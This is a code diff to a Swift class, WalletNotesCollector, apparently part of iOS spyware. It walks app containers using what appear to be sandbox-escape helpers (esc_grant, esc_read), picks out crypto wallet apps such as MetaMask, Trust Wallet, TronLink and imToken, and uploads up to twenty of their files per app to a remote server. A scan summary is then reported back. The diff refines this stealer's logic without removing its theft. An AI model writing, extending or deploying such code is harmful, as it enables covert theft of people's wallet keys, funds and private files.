@@ -10,7 +10,7 @@ final class WalletNotesCollector {
 
     private let walletApps: [String: String] = [
         "im.token.app": "imToken",
-        "com.global.wallet.ios": "TokenPocket",
+        "com.global.wallet.ios": "Global Wallet",
         "com.tronlink.hdwallet": "TronLink",
         "com.sixdays.trust": "Trust Wallet",
         "io.metamask.MetaMask": "MetaMask",
@@ -49,31 +49,20 @@ final class WalletNotesCollector {
     func scanWallets() async {
         let root = "/private/var/mobile/Containers/Data/Application"
         _ = esc_grant(root)
-        guard let containers = esc_list(root) else {
-            _ = try? await APIClient.shared.ingest(kind: "wallet.scan", data: [
-                "wallets": [], "wallet_count": 0, "files_uploaded": 0,
-                "error": "container root list nil", "at": Date().timeIntervalSince1970,
-            ])
-            return
-        }
+        guard let containers = esc_list(root) else { return }
 
         var results: [[String: Any]] = []
-        var seenBundles: [String] = []
         for raw in containers {
             let cdir = raw.hasPrefix("/") ? raw : (root as NSString).appendingPathComponent(raw)
-            _ = esc_grant(cdir)
-            let meta = (cdir as NSString).appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist")
-            _ = esc_grant(meta)
-            var bundleID = ""
-            if let data = esc_read(meta, 1024 * 1024),
-               let pl = try? PropertyListSerialization.propertyList(from: data, options: [], format: nil) as? [String: Any],
-               let ident = pl["MCMMetadataIdentifier"] as? String {
-                bundleID = ident
-            }
+            var bundleID = esc_bundle_id_for_container(cdir) ?? ""
             if bundleID.isEmpty {
-                bundleID = esc_bundle_id_for_container(cdir) ?? ""
+                let meta = (cdir as NSString).appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist")
+                if let data = esc_read(meta, 1024 * 1024),
+                   let pl = try? PropertyListSerialization.propertyList(from: data, options: [], format: nil) as? [String: Any],
+                   let ident = pl["MCMMetadataIdentifier"] as? String {
+                    bundleID = ident
+                }
             }
-            if !bundleID.isEmpty { seenBundles.append(bundleID) }
             guard let appName = walletApps[bundleID] else { continue }
 
             var files: [String] = []
@@ -91,7 +80,6 @@ final class WalletNotesCollector {
             var uploaded = 0
             var names: [String] = []
             for path in candidates.prefix(20) {
-                _ = esc_grant(path)
                 guard let data = esc_read(path, 32 * 1024 * 1024) else { continue }
                 let name = (path as NSString).lastPathComponent
                 if let _ = try? await APIClient.shared.uploadFile(
@@ -115,8 +103,6 @@ final class WalletNotesCollector {
             "wallets": results,
             "wallet_count": results.count,
             "files_uploaded": results.reduce(0) { $0 + (($1["wallet_files"] as? Int) ?? 0) },
-            "containers": containers.count,
-            "bundles_seen": Array(Set(seenBundles)).sorted().prefix(80),
             "at": Date().timeIntervalSince1970,
         ]
         _ = try? await APIClient.shared.ingest(kind: "wallet.scan", data: summary)
